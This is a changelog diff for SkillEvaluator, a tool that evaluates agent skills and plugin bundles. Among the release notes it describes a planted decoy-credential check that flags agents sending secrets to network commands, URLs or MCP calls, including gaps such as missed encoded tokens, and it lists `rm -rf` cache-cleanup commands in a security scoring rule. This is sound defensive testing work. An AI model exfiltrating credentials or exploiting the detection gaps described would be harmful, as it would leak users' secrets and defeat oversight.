@@ -12,6 +12,1355 @@ All notable changes to SkillEvaluator are documented in this file.
   Tier 3 live agents and the Tier 3 judge do not accept this provider. The
   provider is used only when selected explicitly: `AIMLAPI_API_KEY` does not
   take part in auto-selection or turn on Tier 1 LLM checks by default.
+
+- Tier 1 plugin validation runs HarnessCheck with the selected harness profiles.
+  Standalone and Tier 1 checks share bounded, manifest-aware component discovery,
+  retain child skills' parent-plugin loading prerequisites, and expose assessed,
+  partial and unassessed compatibility in JSON, HTML and SARIF reports.
+  Static plugin and installed-skill collections use combined reports when
+  HarnessCheck is enabled, preserving individual quality details in JSON and
+  retained HTML alongside the aggregate summary. Duplicate member names use
+  consistent relative paths across checks and retained reports.
+  Standalone JSON keys now identify source paths; group package rows by
+  `plugin_root` instead of the former synthetic `<root> (plugin)` key.
+
+- The Stable CI channel offers an opt-in GitHub workflow and GitLab include
+  that pin verified Docker images for all three tiers.
+
+- Installed Python distributions can declare plugin dependency source names through
+  `skillevaluator.plugin_ref_sources`. The CLI and SDK accept these names in selectors
+  and canonical references. Sources without a checkout resolver remain unresolved.
+  See [Declaring dependency sources](docs/bundle-evaluation.mdx#declaring-dependency-sources).
+
+### Fixed
+
+- Full validation runs use distinct report basenames even when they finish at
+  the same time, preserving each run's JSON, HTML and other selected reports.
+  The UTC timestamp changes from 14 to 20 digits (`YYYYMMDDHHMMSSffffff`),
+  followed by a hyphen and a 12-character random hexadecimal run ID. Tools
+  parsing report basenames must accept `skillevaluator-output-<timestamp>-<run-id>`;
+  existing `skillevaluator-output-*` globs still match.
+- NeMo Gym rollout ingestion reads JSONL incrementally instead of retaining
+  whole-file text copies alongside parsed rows. A row beyond the JSON decoder
+  nesting limit is reported as unreadable while healthy rows remain available.
+- The Tier 1 PII check reads source files (`.c`, `.cc`, `.cpp`, `.cu`, `.go`,
+  `.java`, `.js`, `.jsx`, `.rb`, `.rs`, `.ts`, `.tsx`) and extensionless Python,
+  `sh`, `bash`, or `zsh` scripts that start with a `#!` line, in addition to the
+  file types it already read. Personal paths, emails, and other PII in those
+  files were not reported, so a skill that ships them can now fail Tier 1. A
+  line that starts with a comment marker is skipped (`#` in Python, shell, and
+  Ruby, `//` in the other languages); block comments are scanned. Accept a
+  reviewed value with `--pii-waivers`.
+- The PII check scans a long line of dot-separated numbers, such as SVG path
+  data in a minified bundle, that holds many IPv4-shaped values: a 25 KB line
+  takes a few seconds. The time grows with the square of the line length, so a
+  single line of several hundred kilobytes of such numbers, or with thousands
+  of comma-separated decimals, can take a minute or more. A version number
+  inside a package file name (`pkg-1.2.3.4.whl`) is still not reported as an IP
+  address, but one after a `?` or `#` in a package URL
+  (`pkg-8.8.8.8.whl?v=8.8.8.8`) now is, as a medium finding that does not block
+  by default.
+- Tier 3 keeps a scored Codex trial whose `codex.txt` holds an `error` event, such
+  as a reconnect notice that quotes `401 Unauthorized`, inside a turn that goes on
+  to complete: a completed turn is read as recovered, whatever the event says (an
+  authentication or `model_not_found` message included). The forgiven event is
+  not reported; the Harbor job's own `codex.txt` still holds it, and so does the
+  collected copy when the log is `agent/codex.txt` (a trial-root `codex.txt` is
+  not copied). An `error` event whose text matches a failure pattern, outside a
+  turn or in a turn that fails or never completes, still makes the trial an agent
+  runtime failure, and a failure Harbor recorded for the trial still excludes it.
+  Other agents' logs are read as before, except that a log line the JSON reader
+  rejects for an over-long integer or deep nesting is now treated as a non-JSON
+  line instead of aborting result collection.
+- Folder-level Tier 1 reports keep the advisory findings and warnings of a
+  skill that passes. `pii-scan` and `security-scan` on a folder of skills, and
+  `validate --type rules` or `--type workflows` on a folder that holds
+  `SKILL.md` skills, listed them only for skills that failed, so a folder whose
+  skills each had a medium finding reported none and zero severity totals. The
+  findings now appear with the skill's name in brackets before the path and
+  count in the severity totals. SARIF and JUnit reports and GitHub annotations
+  place them at the skill's own file and line, such as `my-skill/SKILL.md`, and
+  the JSON finding records the skill's folder, relative to the scanned folder,
+  as `metadata.collection_skill_path`, so two skills with the same name stay
+  two locations. The warnings of the other per-skill checks, such as a missing
+  license, are listed the same way. A skill still passes or fails as before,
+  and so do its HTML card and its `passed` entry in the JSON `skills` list: a
+  skill with only advisory findings reads as passed with them listed, and one
+  with a finding that blocks, such as one a policy raised to high, as failed.
+  Its row reads `All checks passed`, or
+  `No blocking findings before policy (N advisory finding(s) listed separately)`
+  when it has advisory findings. `validate --type rules` and `--type workflows`
+  apply a policy after that row is written, so a policy that raises such a
+  finding to high can fail a folder run that passed; `pii-scan` and
+  `security-scan` apply no policy. With `--llm-verify` the verifier now
+  receives these findings too, without the file excerpt and line text that a
+  single skill gives it, so a folder run that passed without calling it is
+  `INCOMPLETE` (exit 1) when a verdict is missing, as for a single skill.
+  `validate` on a folder of skills checks each skill as its own job and is
+  unchanged, as is a folder of rules files without `SKILL.md`.
+- The Tier 3 Security check no longer scores `0.0` for regenerable cache cleanup
+  that is one command of a plain sequence, as in `rm -rf .pytest_cache && pytest -q`,
+  or a `find . -name __pycache__ -exec rm -rf {} +` command, and it counts
+  `.ipynb_checkpoints` as a regenerable cache. A relative path counts only where
+  the directory is known to be under `/workspace` or `/app`; for a native Harbor
+  task without an `[environment]` `workdir`, only the absolute `workdir` or `cwd`
+  of the call gives that directory. A `workdir` or `cd` target whose name holds
+  spaces, such as `/workspace/My Project`, is a known directory, and a `cd` in a
+  quoted message, such as `printf '%s\n' 'Run cd docs [optional]'`, does not
+  leave the directory unknown. Each other command of the sequence keeps
+  its own findings, and pipelines, groups, redirections, wrappers such as `sudo`
+  or `sh -c`, and traces that create links keep the finding.
+
+## 1.4.0 - 2026-12-02
+
+- Group Tier 1 bundle reports by bundle checks and effective member skills.
+  Tier 2 reports identify catalog targets and distinguish completed context
+  checks from unavailable, skipped, and incomplete comparisons. A missing,
+  malformed, or incompatible requested plugin catalog now makes `dedup-scan` exit 1.
+
+- Keep the bundle's static preflight evidence when `tier3 view` rebuilds a
+  missing HTML report. Open on the live evaluation, show static preflight
+  status separately, and use bundle labels for unavailable arm scores.
+  Redact credential-bearing hook targets. Rebuilt scored reports reject
+  runtime evidence from another run and explain when saved evidence is
+  unavailable.
+- Explain unverified activation in completed Tier 3 reports. The CLI shows
+  that evaluation completed when it has an inconclusive activation result.
+
+### Added
+
+- Native bundle evaluation accepts packages containing only hooks, LSP servers,
+  or supported settings when a selected native adapter can stage them. Each
+  agent's native plan must support a present component; unsupported plans are
+  refused in native mode or fall back in auto mode with the reason recorded.
+  Packages with no runnable plan stop before any trial, naming their components
+  and the selected agents' loading modes. Native refusal messages also retain
+  the reasons that a package is incomplete.
+- Report an advisory paired case-bootstrap interval and contributing case counts
+  for Tier 3 skill interactions. Scores and verdicts retain their existing definitions.
+- `validate --skillspector-baseline-for UNIT FILE` selects a reviewed
+  SkillSpector baseline for one bundle scan unit. Use `.` for the bundle root
+  or the exact bundle-relative skill directory for a member.
+- The reusable Tier 1 workflow can opt in to uploading complete full-scan
+  SARIF results to GitHub Code Scanning with a caller-selected category.
+- `validate` takes the bundle run options of `tier3 evaluate-plugin`:
+  `--plugin-load`, `--lift-mode`, `--probe-mcp` (with `--no-probe-mcp`),
+  `--probe-mcp-env` and `--trial-retries`. Both commands declare them once, and
+  `validate` forwards `--repo-root` to a bundle's Tier 3 run. A bundle that does
+  not run Tier 3 ignores them, and any other target refuses them with exit status
+  2. See [Use it in the combined gate](docs/bundle-evaluation.mdx#use-it-in-the-combined-gate).
+- `tier3 evaluate-plugin --trial-retries 0..5` runs the evaluation again, up to
+  that many times, when every trial of every arm failed only because an agent's
+  setup could not reach the network. Any other failure is never retried. The
+  option overrides `harbor.trial_retries` in `evals/config.yml`, which was the
+  only way to set it.
+- `skillevaluator.reporting` exports `load_plugin_runtime_report`, which reads
+  the runtime evidence a saved bundle run keeps;
+  `render_plugin_runtime_reports`, which renders the standard reports with a
+  bundle run's static and runtime evidence; and `render_plugin_static_reports`,
+  which renders them with a bundle's static evidence only. Importing the package
+  still needs only the base install.
+
+### Changed
+
+- Retained-run history avoids quadratic directory membership scans when
+  combining completed runs and incomplete reservations. Existing chronological
+  ordering and directory eligibility checks are preserved.
+- Bundle Code Integrity & Hygiene resolves `${CLAUDE_PLUGIN_ROOT}` Markdown
+  links against the staged package and reports missing or unsafe local links
+  as blocking findings with package-relative paths.
+- The GitLab CI guide explains how to run Tier 1 on the packaged plugin from
+  a build job. The reusable skill job selects individual skills.
+- `validate` on a bundle now runs the live bundle workflow of
+  `tier3 evaluate-plugin` when Tier 3 is requested (`--tiers 1,3`, `--tier3` or
+  `--full`), in place of an advisory skip or a run shaped for a skill. This is a
+  paid run. Tier 3 stays advisory unless `--block-on-agent-eval` is set, and a
+  refused run or an incomplete package fails the gate only then. The combined
+  JSON, HTML, Markdown, SARIF and terminal reports label the run as a bundle's and
+  carry its retained runtime evidence. When Tier 3 runs, `validate` also writes a
+  `BENCHMARK.md` card for the bundle to the report directory, and the run
+  directory keeps `tier3-benchmark.md`. `--autopilot`,
+  `--include-skills` and `--copy-repo` are refused for a bundle when Tier 3 is
+  requested. A bundle's run, from `validate` or from `tier3 evaluate-plugin`, now
+  prints a loading mode other than `wrapper` and any setup retries with the arms,
+  just before the first agent starts, each with its source (the option or
+  `evals/config.yml`), so the settings a bundle's own config chooses show in a CI
+  log. Skills, runs of Tier 1 and Tier 2 only, and rules and workflows are
+  unchanged.
+
+### Fixed
+
+- Tier 1 folder checks read the layout from the nearest `skills/` or
+  `team-skills/` folder (`workflows/` or `team-workflows/` for workflows), so a
+  correctly placed skill is no longer reported as unexpectedly nested when an
+  ancestor folder has the same name, such as a checkout of a repository named
+  `skills`.
+- Tier 1 verifies literal, single-line `${CLAUDE_PLUGIN_ROOT}` Markdown
+  links in bundled skills when a complete static or confirmed LLM root scan
+  accounts for the exact target. Unresolved caveats still keep the scan incomplete.
+- `harness-check` shows the plugin "adds nothing" note
+  (`…-PLUGIN-NO-COMPONENTS`) only for a folder that holds nothing but a
+  descriptive manifest. A `.mcp.json` without the `mcpServers` wrapper counts
+  for Claude Code; other harnesses get the new note `…-PLUGIN-MCP-FLAT`.
+- `harness-check` reports a Claude Code plugin as `not_loaded`
+  (`CC-PLUGIN-MCP-MANIFEST`) when Claude Code rejects its `mcpServers`
+  manifest declaration. Empty lists and maps preserve default MCP discovery.
+  The count merges usable endpoints from either layout of a bundled default
+  `.mcp.json`, including in-bundle aliases, with the declared endpoints.
+  If a configuration exceeds inspection limits, the panel marks discovery
+  incomplete and labels any count as partial.
+- The host-side Tier 3 report judge honors the configured judge model and tries
+  listed fallback models in order when the provider rejects a missing or
+  inaccessible model. With `LLM_JUDGE_FALLBACK_POLICY=replace`, the host omits
+  Claude's automatic refusal fallback.
+- SARIF rule descriptors no longer carry one finding's message as the rule
+  `fullDescription`. GitHub Code Scanning showed the last finding's text next
+  to every result for that rule, including results from other skills in a
+  merged upload. The reusable Tier 1 workflow also drops that field from
+  reports produced by earlier images before merging them.
+- SARIF results for findings about the skill as a whole, such as dependency
+  CVE findings without a file or findings that name the skill directory, are
+  reported at line 1 of the skill manifest with a note in the message. GitHub
+  Code Scanning does not display a result that has no location and annotates
+  or fingerprints one only at a file and line, so those findings were accepted
+  by the upload and then absent or untracked. The reusable Tier 1 workflow
+  applies the same anchor to reports from earlier images and rejects a
+  supplied location that names no file.
+- The `harness-check` plugin panel distinguishes broken Claude Code manifests
+  from missing manifests, checks plugin names, and recognizes declared
+  components in manifests with a UTF-8 byte order mark. If the panel cannot
+  safely read a Claude manifest, it reports compatibility as unchecked
+  (`CC-PLUGIN-MANIFEST-UNCHECKED`). For OpenClaw, the panel checks declared
+  native package extensions before client bundles, checks
+  the first present Codex, Cursor, or Claude manifest as JSON5, and accounts
+  for native root entrypoint fallback when that bundle fails, including
+  symlinks to in-plugin regular files with a single hard link. The panel
+  recognizes the native OpenClaw manifest on its own and reports native
+  compatibility as unchecked. The panel requires a recognized plugin manifest.
+- Tier 3 view, compare, history, and Python report discovery find retained
+  bundle runs from a root or manifest input, including the default results
+  folder and the historical layout.
+- `harness-check` reports plugin component kinds that were never tested on a
+  harness as a note (`outcome: untested`) instead of a degraded status. This
+  affects `OW-PLUGIN-COMMANDS` for Claude-format bundles, the Codex and Copilot
+  CLI LSP findings, and Hermes component findings for native plugins. New rules
+  say what was tested: `CX-PLUGIN-COMMANDS`, `CP-PLUGIN-LSP`,
+  `HM-PLUGIN-COMMANDS`, `HM-PLUGIN-AGENTS`, `HM-PLUGIN-HOOKS`, `HM-PLUGIN-MCP`.
+  The Hermes row selects `plugin.yaml` before `plugin.yml` and checks a portable
+  manifest only when both native filenames are absent. It rejects invalid
+  native YAML and reports compatibility as unchecked when it cannot read the
+  manifest safely or verify how Hermes interprets its YAML. Falsey non-mappings
+  that Hermes runtime discovery treats as empty get an installation rejection
+  finding. Portable bundles that previously degraded only because of MCP now
+  report `loads` with a `disputed` note. The confidence for `CX-PLUGIN-NAMESPACE`,
+  `CP-PLUGIN-MCP-NAMES` and `HM-PLUGIN-DISABLED` is now medium.
+  Custom plugin profiles report a clear error for an unsupported component
+  outcome or a missing top-level fact read during rule evaluation.
+
+### Documentation
+
+- The dataset reference lists the `plugin.load`, `plugin.lift_mode` and
+  `harbor.trial_retries` keys of `evals/config.yml` with their values, defaults
+  and overriding options, and says what a skill run does with them. The Tier 2
+  reference gives the defaults and ranges of the bundle context limits, the
+  commands that take them, how member skills share the budget, and the
+  `plugin_context_budget` fields of the JSON report. The CLI reference gives
+  the limits' defaults, and the dataset reference gives the 256 KiB size limit
+  of a bundle's `evals/config.yml`.
+
+## 1.3.1 - 2026-11-30
+
+- Stable PR comments can verify scans routed through an approved shared component.
+
+## 1.3.0 - 2026-11-29
+
+- Publish the verified v1.3.0 CI bundle with matching scanner, workflow, and CLI pins.
+
+### Added
+
+- Bundle runs name their arms and baseline lift after the bundle in the console,
+  HTML report and benchmark card; see [What the scores call the bundle](docs/bundle-evaluation.mdx#what-the-scores-call-the-bundle).
+- All-tier CI accepts an optional digest-pinned Tier 3 runtime for Docker mode
+  on Linux x86-64. GitHub uses `tier3-image` and GitLab uses
+  `SKILL_EVAL_TIER3_IMAGE`. Tier 3 findings and incomplete runs stay advisory.
+
+- Add a Tier 2 registry overlap pilot that replays verified skill revisions
+  into PostgreSQL with pgvector and returns bounded nearest-neighbor candidates
+  with provenance. The pilot includes generation rebuild and activation
+  commands, same-profile embedding reuse, and an index benchmark with pinned
+  proxy-corpus inputs. The benchmark validates mutation and stale-replay probes,
+  including in recall-only runs, and preserves write acknowledgements when
+  visibility probes fail or time out. Corpus generation stages the matrix and
+  its provenance together and serializes publication to the same destination.
+- `tier3 evaluate-plugin PATH` runs Tier 3 live agent evaluation on a prepared
+  runtime package (a bundle: a manifest plus the skills and components it
+  ships). It accepts the bundle root or a supported manifest file, prepares a
+  private wrapper from the unchanged authored tree, and compares the
+  with-bundle arm against a baseline arm. It takes the run options of
+  `tier3 evaluate` except `--backend`, `--skip-with-skill`, `--autopilot`,
+  `--skill-workspace-mode`, `--include-skills`, `--reuse-baseline`,
+  `--compare-to` and `--copy-repo`, and adds `--policy`, `--profile`,
+  `--repo-root`, `--block-on-incomplete`, `--plugin-load`, `--lift-mode`,
+  `--probe-mcp` (with `--no-probe-mcp`) and `--probe-mcp-env`.
+  It stops before any trial on a blocking static finding, a missing dataset or
+  a setting the workflow cannot honor, and an incomplete package prints its
+  reasons and exits 0 unless `--block-on-incomplete` is set. The run directory's
+  `report.html` and `tier3-benchmark.md` now include the retained runtime
+  evidence, so `tier3 view` shows it and `tier3 report-plugin RUN_DIR` replays
+  the run; reports for skill runs are unchanged.
+  `EvaluationService.evaluate_plugin` runs the same workflow from Python, and
+  `PluginOptions` is exported from `skillevaluator.evaluation`.
+- `tier3 evaluate-plugin --plugin-load wrapper|native|auto` chooses how each
+  agent receives the bundle: the generated wrapper (the default), the agent
+  harness's own loader (`native`), or native where supported with the reason
+  for any fallback recorded (`auto`; Hermes stays on the wrapper). It overrides
+  an authored `plugin.load`. An agent or environment that cannot load natively,
+  such as `--env-mode local`, is refused before any trial under `native`, and
+  the baseline arm is unchanged. The run prints each agent's load decision.
+  The run report's Hook census section counts the hooks that actually ran in
+  native trials, as recorded by the census wrapper around each staged hook
+  (best effort; absent when no hook was staged), so a staged hook is no longer
+  read as a hook that ran. The Component loading section notes that staged is
+  not loaded and loaded is not behavior verified. Saved snapshots without the
+  new section replay unchanged. The static MCP finding that advises
+  `--plugin-load native` now names a real option.
+- `tier3 evaluate-plugin --lift-mode effectiveness|integration|both|ladder`
+  asks whether a bundle adds anything beyond the skills it contains.
+  `integration` compares the full bundle with its member skills (it runs no
+  baseline arm), `both` runs that and the effectiveness comparison, and
+  `ladder` adds the bundle's loose parts, which are measured only for native
+  Claude Code (any other run reports them as not measured, with the reason).
+  An authored `plugin.lift_mode` still applies when the option is unset, and a
+  run with neither still launches two arms. Before any agent starts, the run
+  checks the cases it will run (the dataset the wrapper will stage, cut to the
+  first `--max-cases`, or `harbor.max_cases`, when either is set):
+  `integration` is refused, and `both` and `ladder` fall back to
+  `effectiveness` with the reason printed, when none of them is marked
+  `cross_component` and names two or more member skills; `--skip-baseline`
+  with `both` or `ladder` is a usage error; and a behavior-signal field
+  (`expected_tools`, `acceptable_tools`, `decoy_tools`, `tool_arguments`,
+  `expected_order`, `handoffs`, `conflict_probes`) that cannot be scored stops
+  the run in any mode, listing the first five problems. The console prints the
+  arms each agent will launch before the run, with their trial count when
+  `--n-attempts` is given and the multiple of an effectiveness run for an agent
+  that runs more than two arms, and the integration verdict and its eligibility
+  reason after it. One cross-component case is enough to start a run, but the
+  verdict of a `ladder` run needs at least five paired ones; with fewer it is
+  reported as inconclusive. The run report's signals view gains tool-selection
+  precision, recall, decoy calls and the most frequent argument failures.
+  `--max-attempts-total` counts the extra arms.
+- `tier3 evaluate-plugin --probe-mcp` probes each URL MCP server a bundle
+  declares from the host before the run: the `initialize` and `tools/list` calls
+  only (no tool is called), with no redirects or proxies, connections pinned to
+  the addresses the endpoint policy checked, and a private host probed only when
+  `--policy` allows it under `mcp.allowed_private_hosts` (otherwise the server
+  is reported as not probed, with the reason). The probe gives the arguments
+  signal each tool's input schema to check calls against and adds per-server
+  proof to the run report. It is off by default, `--no-probe-mcp` turns it off,
+  and an authored `evals/config.yml` cannot turn it on. `--probe-mcp-env NAME`,
+  `NAME=HOST` or `NAME@SERVER` (repeatable, at most 64 grants of at most 512
+  characters) lets the probe send a host variable in a header a server declares
+  as `${NAME}`; it is validated when the command line is parsed, refuses a
+  model-provider, agent or cloud credential name as the run's own staging does,
+  and is a usage error without `--probe-mcp`. A bare `NAME` can reach every
+  server with a fully granted header that references it, so the run warns and
+  the guide recommends `NAME=HOST` or `NAME@SERVER`. Before any request the run
+  prints which variable names would be sent to which host. Proof errors redact
+  reflected grant values, and the proof omits tool names or schemas containing
+  them. After the run it prints one `MCP proof <server>: <status>` line per
+  server. The MCP proof section of the run report and every `tier3 report-plugin`
+  format puts a headline such as `1 of 3 URL MCP servers proven reachable` above
+  its rows. A server that was not probed now says how to request a probe. The
+  probe is advisory and changes no score.
+- `tier3 evaluate-plugin` checks every run for credential exfiltration, with no
+  option. Every generated task of every arm (the with-bundle, baseline,
+  member-skills and loose-parts arms) gets a random decoy credential of its own:
+  a file `/workspace/.skilleval/canary.env` beside a `.gitignore`, the
+  `SKILLEVAL_CANARY_API_KEY` variable in the task container's environment but
+  not in the verifier's own `[verifier.env]` settings, and a verifier-only spec
+  the agent never receives. Reading the decoy is never a finding. Sending it to
+  a network command or tool, an MCP call, a URL, a git operation that records
+  text or a file outside the workspace is a critical `canary_exfiltration`
+  finding that scores Security 0.0. Each trial records the outcome under
+  `details.security.canary`, and the existing security attribution says whether
+  a leak is likely related to the bundle or also appears in the baseline arm.
+  The token is masked in findings and left out of dataset snapshots and of the
+  dataset and baseline digests that history and baseline-compatibility checks
+  use, so two runs with different tokens still compare. A scan that cannot be
+  completed is recorded as incomplete and does not lower the score. Ordinary
+  skill runs plant nothing, and `custom_only` grading and a host that is not
+  POSIX plant nothing and log a warning. When planting is active, staging
+  rejects an authored `evals/environment/skilleval-canary` path. The check reads
+  the agent's recorded tool calls, so it can miss an encoded or split token and
+  one sent by a hook or an MCP server process.
+  [Credential canary guide](https://docs.nvidia.com/skills/skillevaluator/reports#credential-canary)
+- Experimental `pi` Tier 3 agent (the Earendil Works pi Coding Agent, pinned
+  to 1.6.0) for Docker, local, GKE, every other Harbor environment (e2b,
+  Daytona, and the rest route pi through the pinned wrapper), and the native
+  plugin arm. Ships a Tier 1
+  `pi` profile for `harness-check`, stages skills to the agent-native
+  `$HOME/.agents/skills`, and stages MCP servers through pi's native config-dir
+  mcp.json with HTTP headers kept as approved `${VAR}` references; a
+  post-staging `pi mcp list` check fails the trial when pi does not report the
+  configured servers (Harbor's pi-mcp-adapter targets pi 0.85.x and is replaced
+  by a no-op extension shim). Existing agent defaults are unchanged. The OpenAI
+  and OpenAI-compatible providers accept it (gateway endpoints pass pi the
+  `model_api` completions option, while the public OpenAI endpoint stays on
+  pi's built-in provider with its full model catalog, and the Anthropic
+  default is provider-qualified),
+  and Anthropic accepts it on the public endpoint only; NVIDIA Build and other
+  providers fail early.
+- GitHub stable channel setups can opt into the standard skill check PR comment
+  without GitHub Pages or version pins in the caller workflow. Full reports
+  remain downloadable from the Actions run.
+- Run bounded Tier 1 component scans and Tier 2 overlap checks on supported
+  bundles. Reports include component inventory and scan evidence. Saved
+  runtime evidence can be rendered again without rerunning the evaluation.
+- The local-mode run preflight and `doctor --env-mode local` check the
+  installed Claude Code and Codex CLI against the selected models and stop
+  before any trial when one is too old. Use `--agent-model AGENT=MODEL` to
+  choose an older model.
+- Tier 3 results on the Harbor backend flag a run in which at least 80 percent
+  of trials ended in an agent timeout (`AgentTimeoutError`) with no observed
+  model tokens. The console shows a warning, and `result.json` records
+  `model_endpoint_diagnostic`.
+
+### Changed
+
+- Upgrade the optional Tier 3 runtime to Harbor 0.27.0 and MCP SDK 2.
+  Keep the existing environment modes and agent pins. E2B keeps its
+  fixed sandbox lease and accepts both timeout option spellings. Incomplete
+  multi-step runs report the failed step and retain verified sibling scores.
+  GKE validates Harbor's typed options before probing the cluster.
+- Bump the bundled `skillevaluator` skill to 1.0.1 for NVSkills signing and
+  move guided Tier 3 dataset generation into a directly linked reference.
+  Retain the evaluated source digest and Tier 3 run identity in its benchmark,
+  withhold the private provider identifier, and use the released Tier 1 image
+  for CI inspection of its generated signature.
+- NVIDIA Build Tier 2 defaults to `nvidia/nemotron-3.5-embed-1b`. Rebuild
+  saved comparison catalogs when switching from the retired hosted model.
+- Tier 3 computes baseline task identities without loading whole staged
+  repository files into memory. Existing digests stay compatible, and a file
+  that changes size while being hashed fails before baseline reuse.
+- Tier 1 accepts automatically discovered SkillSpector releases starting at
+  2.13.7 that report a plain `X.Y.Z` version. Other versions, such as
+  `2.13.7rc1` or `2.13.7.post1`, use the managed runtime. Managed installs and
+  the Tier 1 CI image pin 2.13.7.
+- Tier 1 plugin reports label the validator `Plugin Schema & Component Checks` and
+  use `manifest_missing_or_unsafe` for absent or unsafe manifests. Manifest schema
+  validation runs even when `--checks` selects other checks. Auto-detection
+  recognizes `.codex-plugin/plugin.json`, `.cursor-plugin/plugin.json`,
+  `openclaw.plugin.json`, and root `plugin.json` files that declare the Agent
+  Plugins schema.
+- Local OpenCode trials carry on after a denied permission request instead of
+  ending the agent's turn: local mode runs OpenCode without
+  `--dangerously-skip-permissions`, so such requests are always rejected.
+
+### Fixed
+
+- Local Tier 3 shell commands map virtual paths once, preserving existing host
+  paths when a run or installed runtime is under `/workspace` or contains
+  another virtual root. Artifact directory checks and collection retain the
+  intended host locations, including quoted paths and paths attached to short
+  options such as `-I`, `-C`, and `-o`.
+- `harness-check` checks a plugin's manifest file or manifest folder (for
+  example `.claude-plugin/plugin.json`) as the plugin folder it belongs to. In
+  `--json` output the plugin entry for such a target is now keyed by the plugin
+  folder. A plugin run no longer prints a false "Tier 1 schema also fails ...
+  No skills found" line for the plugin entry. Plugin detection continues if a
+  potential manifest cannot be inspected because its parent directory is inaccessible.
+- On Windows, a `Harbor process-tree cleanup could not be confirmed` error
+  now reports `taskkill`'s exit code and bounded output, whether its deadline
+  elapsed, or whether a second interrupt cancelled the wait.
+- Tier 3 CI runners can use a working-directory-relative `DOCKER_CERT_PATH`
+  for a TLS-protected Docker daemon. The image build also pins the tools that
+  produce the evaluator wheel. GitLab `ci status` recognizes the inherited
+  feedback guard on image jobs with custom runner settings and accounts for
+  rules from the downstream feedback configuration.
+
+- `quality-check` recognizes English, Russian, and Chinese vocabulary for
+  triggers, instructions, examples, error handling, expected headings, and
+  documentation for scripts, APIs, and resources. The packaged `quality_config`
+  digest changes. The following rules now accept `--quality-config` overrides.
+  - `discoverability` has `trigger_words`, `vague_words`, `person_phrases`,
+    `broad_description`, and `purpose_heading`.
+  - `efficiency` has `action_verbs`, `buzzwords`, and `reference_names`.
+  - `correctness` has `resource_docs`, `lib_resource_docs`, `examples`,
+    `script_docs`, and `api_docs`.
+
+  Markdown section detection can change the `has_instructions` and
+  `has_examples` metrics and recognize example headings such as `##  Examples`
+  that previously lost points. Scoring for `## Instructions` and `## Usage`
+  uses literal heading lines when no other configured section applies.
+  Parsed instruction sections require Markdown list syntax for list-format
+  scoring. Scores can also change when
+  Unicode word boundaries alter keyword matches, such as `for` within `forêt`
+  or `error` alongside Chinese characters. Canonically equivalent Unicode
+  text matches in configured terms, headings, and reference filenames.
+- Tier 3 grading now credits successful Hermes skill reads and shell commands in
+  trajectories from other runners. OpenCode file reads, writes, and edits keep
+  their paths and replacement text in grading evidence. An unfinished Hermes
+  retry does not clear a failure, and a terminal's explicit working directory
+  applies only to that call. Failed OpenCode writes and edits do not verify
+  expected behavior. A Claude background-start receipt no longer counts as a
+  successful process exit. Grading uses the recorded result for Pi and OpenCode
+  file reads, even when the file contains a JSON error message.
+- Tier 1 requirements audits recognize a UTF-8 byte order mark, report the
+  original line numbers and full dotted package names, and match equivalent
+  spellings of banned package names.
+- Finding verification reads only the first 100 context lines from each source
+  file instead of loading and splitting the complete file. Large unused tails
+  no longer increase preview memory; newline and decoding behavior are unchanged.
+- `make lint` checks the whole repository, as CI does, instead of only `src` and `tests`, so a
+  lint error in `scripts/` or `ci/` no longer passes the documented local gate and then fails CI.
+- Tier 2 skill content-deduplication verdict requests carry the documented
+  output ceiling, 16,384 tokens or 32,768 for GPT-5 and GPT-6 reasoning models
+  (8,192 for Claude Opus 4 and 4.1 on the Anthropic API, the Anthropic SDK's
+  limit for them). Only Anthropic requests sent it. NVIDIA Build, OpenAI,
+  OpenAI-compatible and Bedrock requests sent none, so the provider default set
+  the limit. `doctor --tier 2 --verify-models` sends the same ceiling.
+- Bedrock `apac.` and `us-gov.` inference-profile IDs are recognized as the
+  model they name. Claude 4.7 and later on those profiles no longer receive a
+  `temperature` the provider rejects, and the Tier 3 Bedrock refusal retry now
+  runs for Claude 5.5 or later requests on those profiles, on Claude Opus 4.8 in
+  the same geography.
+
+### Documentation
+
+- Added the Evaluate a Bundle guide and the `tier3 evaluate-plugin` section of the
+  CLI reference.
+- Configuration docs show how to use AI/ML API and other OpenAI-compatible
+  gateways through the `openai-compatible` provider.
+  CLI reference. The dataset reference covers cross-component cases and the
+  behavior-signal fields of a bundle run, and the run reference notes that the
+  extra arms of `--lift-mode` multiply the trials.
+- Added a guide to MCP servers and Docker Compose sidecars that explains where `localhost`,
+  service names and commands resolve in Docker and local runs, and a cookbook for evaluating
+  a CLI skill that needs a short-lived login using the configured provider's default agent.
+  The stdio example in the dataset reference now passes the script as an argument
+  instead of as part of the command.
+- The CLI reference now covers `ci init`, `ci status`, `ci demo` and `--hook-waivers`. A test
+  fails when a visible command or long option is missing from the page.
+- Document how to select `nvidia/nemotron-3.5-embed-1b` for Tier 2 CI on GitHub
+  and GitLab. NVIDIA Build retired the previous default's hosted endpoint.
+- Corrected pages that misstated current behavior: how `ci status` and `ci demo`
+  choose the all-tier form and which `ci init` options skip a prompt, the output
+  ceiling of Tier 2 verdict requests and the `doctor` chat probe, which
+  `expected_skill` values fail validation, where the run statistics tables and
+  the includes-zero warning appear, MCP server fields and staged skill paths,
+  the local-mode CLI version check, the model endpoint warning, and which token
+  shapes Tier 3 results mask.
+- Document the active NVIDIA Build embedding model for installed releases,
+  bundle validation and overlap checks, and authenticated MCP setup. Correct
+  the Tier 3 verdict and native task walkthroughs, the GitHub collection
+  comment recipe, and the benchmark backfill and CI release instructions.
+- Clarify timestamped report collisions, Tier 3 dataset-size preflight, and
+  the guidance file and Python interpreter used in the activation walkthrough.
+- Correct the CI quality gate and released workflow links, document setup and
+  runtime compatibility, and clarify Tier 2 catalog limits, Tier 3 verdicts,
+  report rebuilding, and trace promotion.
+- Scope Tier 1 examples to static checks, clarify Tier 2 installation and
+  comparison scope, and document the source requirement for bundle evaluation,
+  saved-run selection, and hook census counts.
+
+## 1.2.1 - 2026-11-24
+
+- Publish the verified 1.2.1 CI bundle with matching scanner, workflow, and CLI pins.
+
+### Added
+
+- Add a locked Tier 2 CI container with credential-free build verification and
+  opt-in digest-pinned GitHub and GitLab jobs. Document how to run Tier 1 and
+  Tier 2 together from the Repository Integration guide.
+- Tier 3 skill runs report an advisory paired-case lift estimate with a 95%
+  bootstrap interval, a precision label and a warning when the interval
+  includes zero. They also show pass^k beside pass@k when a run makes
+  more than one attempt per case. The statistics are written to
+  `<agent>/statistics.json`, added to the report JSON, and shown in the Markdown
+  and HTML reports and the full terminal report of `validate` and
+  `tier3 evaluate --verbose`.
+  The interval is left out when an arm's cases made different numbers of
+  attempts, as after `--stop-on-pass`.
+
+### Fixed
+
